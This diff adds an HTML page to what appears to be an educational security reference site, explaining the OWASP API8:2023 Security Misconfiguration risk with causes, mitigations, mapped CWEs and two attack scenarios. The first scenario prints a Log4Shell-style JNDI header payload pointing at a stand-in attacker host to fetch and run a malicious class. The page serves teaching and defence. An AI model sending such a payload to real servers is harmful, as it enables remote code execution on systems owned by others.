@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>API8:2023 Security Misconfiguration — VulnPedia</title>
+  <link rel="stylesheet" href="../css/style.css" />
+</head>
+<body>
+  <header>
+    <nav>
+      <div class="logo"><a href="../index.html" style="color:inherit;text-decoration:none;">Vuln<span>Pedia</span></a></div>
+      <ul class="nav-links">
+        <li><a href="../owasp-web/index.html">Web Top 10</a></li>
+        <li><a href="index.html">API Top 10</a></li>
+        <li><a href="../owasp-llm/index.html">LLM Top 10</a></li>
+        <li><a href="../owasp-automotive/index.html">Automotive Top 10</a></li>
+      </ul>
+      <button id="theme-toggle">☀️ Light</button>
+    </nav>
+  </header>
+
+  <nav class="breadcrumb">
+    <a href="../index.html">Home</a>
+    <span class="sep">/</span>
+    <a href="index.html">OWASP API Top 10</a>
+    <span class="sep">/</span>
+    <span class="current">Security Misconfiguration</span>
+  </nav>
+
+  <header class="vuln-detail-header">
+    <span class="vuln-code-badge">API8:2023 · RANK #8</span>
+    <h1>Security Misconfiguration</h1>
+    <p class="rank-change">Security misconfiguration can happen at <strong>any level of the API stack</strong> — from network to application. Automated tools exist to find and exploit these issues, including unnecessary services and legacy options.</p>
+  </header>
+
+  <section class="stat-strip">
+    <div class="stat-box"><span class="value">Easy</span><span class="label">Exploitability</span></div>
+    <div class="stat-box"><span class="value">Widespread</span><span class="label">Prevalence</span></div>
+    <div class="stat-box"><span class="value">Easy</span><span class="label">Detectability</span></div>
+    <div class="stat-box"><span class="value">Severe</span><span class="label">Technical Impact</span></div>
+  </section>
+
+  <section class="vuln-body">
+    <div class="vuln-section">
+      <h2>What It Is</h2>
+      <p>Attackers look for unpatched flaws, common endpoints, insecure default configurations, and unprotected files and directories. Security misconfigurations not only expose sensitive user data, but also system details that can lead to full server compromise. The API may be vulnerable if:</p>
+      <ul>
+        <li>Appropriate security hardening is missing across any part of the API stack, or cloud service permissions are improperly configured</li>
+        <li>Latest security patches are missing or systems are out of date</li>
+        <li>Unnecessary features are enabled (e.g., HTTP verbs, logging features)</li>
+        <li>There are discrepancies in how incoming requests are processed by servers in the HTTP chain</li>
+        <li>Transport Layer Security (TLS) is missing</li>
+        <li>Security or cache control directives are not sent to clients</li>
+        <li>CORS policy is missing or improperly set</li>
+        <li>Error messages include stack traces or expose other sensitive information</li>
+      </ul>
+    </div>
+
+    <div class="vuln-section">
+      <h2>Attack Scenarios</h2>
+      <div class="scenario-box">
+        <span class="scenario-label">Scenario 1 — Log4Shell-Style RCE via Header Injection</span>
+        <p>A backend server uses a logging utility that supports placeholder expansion and JNDI lookups (both enabled by default). An attacker sends a request with <code>X-Api-Version: ${jndi:ldap://attacker.com/Malicious.class}</code>. Due to the insecure default configuration and permissive outbound network policy, the logging utility fetches and executes <code>Malicious.class</code> from the attacker-controlled server — achieving remote code execution.</p>
+      </div>
+      <div class="scenario-box">
+        <span class="scenario-label">Scenario 2 — Private Messages Cached in Browser</span>
+        <p>A social network's Direct Message API retrieves new messages but the response does not include the <code>Cache-Control</code> HTTP header. Private conversations get cached by the browser, allowing malicious actors to extract them from browser cache files on the filesystem.</p>
+      </div>
+    </div>
+
+    <div class="vuln-section">
+      <h2>Prevention &amp; Mitigation</h2>
+      <ul class="checklist">
+        <li>Implement a repeatable hardening process for fast, properly locked-down deployments</li>
+        <li>Review and update configurations across the full API stack, including orchestration files, API components, and cloud services (e.g., S3 bucket permissions)</li>
+        <li>Automate continuous assessment of configuration effectiveness in all environments</li>
+        <li>Ensure all API communications use encrypted channels (TLS) — both internal and public-facing</li>
+        <li>Be specific about which HTTP verbs each API permits — disable all others (e.g., HEAD)</li>
+        <li>Implement a proper CORS policy and include applicable Security Headers for browser-accessed APIs</li>
+        <li>Restrict incoming content types/data formats to those meeting business requirements</li>
+        <li>Ensure all servers in the HTTP chain process incoming requests uniformly to avoid desync issues</li>
+        <li>Define and enforce all API response payload schemas, including error responses, to prevent exception traces from reaching attackers</li>
+      </ul>
+    </div>
+
+    <div class="vuln-section">
+      <h2>Mapped CWEs</h2>
+      <div class="cwe-tags">
+        <span>CWE-2 Environmental Security Flaws</span>
+        <span>CWE-16 Configuration</span>
+        <span>CWE-209 Error Message Containing Sensitive Info</span>
+        <span>CWE-319 Cleartext Transmission of Sensitive Info</span>
+        <span>CWE-388 Error Handling</span>
+        <span>CWE-444 HTTP Request/Response Smuggling</span>
+        <span>CWE-942 Permissive Cross-domain Policy</span>
+      </div>
+    </div>
+  </section>
+
+  <nav class="vuln-pagination">
+    <a class="prev" href="api7-server-side-request-forgery.html"><span class="dir">← Previous</span><span class="name">API7: Server Side Request Forgery</span></a>
+    <a class="next" href="api9-improper-inventory-management.html"><span class="dir">Next →</span><span class="name">API9: Improper Inventory Management</span></a>
+  </nav>
+
+  <footer>
+    Built by Saroj Dalwani &middot; VulnPedia &copy; 2026
+  </footer>
+
+  <script src="../js/main.js"></script>
+</body>
+</html>
